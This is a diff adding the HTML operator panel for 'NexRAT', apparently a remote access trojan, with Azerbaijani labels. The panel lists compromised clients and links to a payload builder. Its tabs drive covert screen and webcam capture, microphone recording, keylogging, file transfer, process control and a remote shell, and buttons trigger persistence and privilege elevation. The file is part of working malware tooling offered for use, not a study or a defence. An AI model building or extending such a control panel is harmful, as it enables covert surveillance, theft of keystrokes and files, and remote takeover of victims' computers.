@@ -1,0 +1,104 @@
+<!doctype html>
+<html lang="az">
+<head>
+<meta charset="utf-8">
+<title>NexRAT - Panel</title>
+<link rel="stylesheet" href="/static/panel.css">
+</head>
+<body>
+<div class="app">
+  <aside class="sidebar">
+    <div class="brand"><span class="dot"></span> NEXRAT <small id="onlineCount">0</small></div>
+    <input id="search" placeholder="Filtr...">
+    <ul id="clients"></ul>
+    <div class="sidefoot"><button id="btnRefresh" class="ghost">Yenile</button><a href="/builder" class="ghost">Builder</a><a href="/logout" class="ghost">Cixis</a></div>
+  </aside>
+  <main>
+    <div class="topbar">
+      <div class="who"><strong id="selName">Klient secilmeyib</strong><small id="selMeta"></small></div>
+      <div class="tabs" id="tabs">
+        <button data-tab="system" class="on">Sistem</button>
+        <button data-tab="screen">Ekran</button>
+        <button data-tab="webcam">Kamera</button>
+        <button data-tab="audio">Mikrofon</button>
+        <button data-tab="keylog">Keylogger</button>
+        <button data-tab="files">Fayllar</button>
+        <button data-tab="procs">Prosesler</button>
+        <button data-tab="shell">Shell</button>
+      </div>
+    </div>
+    <div class="content">
+      <section data-pane="system" class="pane on">
+        <table class="kv" id="sysInfo"><tbody></tbody></table>
+        <div class="row">
+          <input id="noteInput" placeholder="Qeyd...">
+          <button id="btnNote">Yadda saxla</button>
+          <button id="btnMsg">Mesaj</button>
+          <button id="btnPersist">Persistence</button>
+          <button id="btnElevate">Admin</button>
+          <button id="btnReboot" class="warn">Reboot</button>
+          <button id="btnShutdown" class="warn">Shutdown</button>
+          <button id="btnUninstall" class="danger">Uninstall</button>
+        </div>
+      </section>
+      <section data-pane="screen" class="pane">
+        <div class="row">
+          <label>FPS <input id="fps" type="number" value="5" min="1" max="30"></label>
+          <label>Keyfiyyet <input id="quality" type="number" value="60" min="10" max="95"></label>
+          <label>En <input id="maxw" type="number" value="1280" min="320" max="3840"></label>
+          <button id="btnScreenStart">Baslat</button>
+          <button id="btnScreenStop" class="ghost">Dayandir</button>
+          <button id="btnShot" class="ghost">Skrinsot</button>
+        </div>
+        <div class="viewer"><img id="screenImg" alt=""></div>
+      </section>
+      <section data-pane="webcam" class="pane">
+        <div class="row">
+          <label>Kamera <input id="camIndex" type="number" value="0" min="0" max="5"></label>
+          <button id="btnCamShot">Snapshot</button>
+          <button id="btnCamStart">Canli</button>
+          <button id="btnCamStop" class="ghost">Dayandir</button>
+        </div>
+        <div class="viewer"><img id="camImg" alt=""></div>
+      </section>
+      <section data-pane="audio" class="pane">
+        <div class="row">
+          <label>Saniye <input id="audioSec" type="number" value="10" min="1" max="120"></label>
+          <button id="btnListen">Dinle</button>
+        </div>
+        <div id="audioOut"></div>
+      </section>
+      <section data-pane="keylog" class="pane">
+        <div class="row"><button id="btnKeyClear" class="ghost">Temizle</button></div>
+        <pre id="keyOut" class="console"></pre>
+      </section>
+      <section data-pane="files" class="pane">
+        <div class="row">
+          <input id="pathInput" placeholder="C:\Users">
+          <button id="btnLs">Get</button>
+          <button id="btnMkdir" class="ghost">Yeni qovluq</button>
+          <label class="filebtn">Upload<input id="uploadInput" type="file" hidden></label>
+        </div>
+        <div id="upProgress" class="prog hidden"><div></div></div>
+        <table class="files"><thead><tr><th>Ad</th><th>Olcu</th><th>Tarix</th><th></th></tr></thead>
+        <tbody id="fileList"></tbody></table>
+      </section>
+      <section data-pane="procs" class="pane">
+        <div class="row"><button id="btnProcs">Yenile</button></div>
+        <table class="files"><thead><tr><th>PID</th><th>Ad</th><th>CPU%</th><th>RAM MB</th><th></th></tr></thead>
+        <tbody id="procList"></tbody></table>
+      </section>
+      <section data-pane="shell" class="pane">
+        <pre id="shellOut" class="console tall"></pre>
+        <div class="row">
+          <input id="shellIn" placeholder="Emr yaz ve Enter bas..." autocomplete="off">
+          <button id="btnShellStart" class="ghost">Yeni sessiya</button>
+        </div>
+      </section>
+    </div>
+  </main>
+</div>
+<script src="https://cdn.socket.io/4.7.5/socket.io.min.js"></script>
+<script src="/static/panel.js"></script>
+</body>
+</html>
